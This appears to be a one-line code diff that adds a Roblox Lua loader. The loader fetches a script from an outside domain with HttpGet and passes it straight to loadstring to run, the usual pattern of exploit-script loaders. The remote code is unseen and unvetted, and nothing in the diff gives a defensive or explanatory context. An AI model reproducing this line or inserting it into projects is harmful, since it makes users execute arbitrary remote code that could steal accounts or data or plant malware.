@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://vxezestudio.online/api/scripts/script_pWAEz6UtTVz1L/stream/init"))()
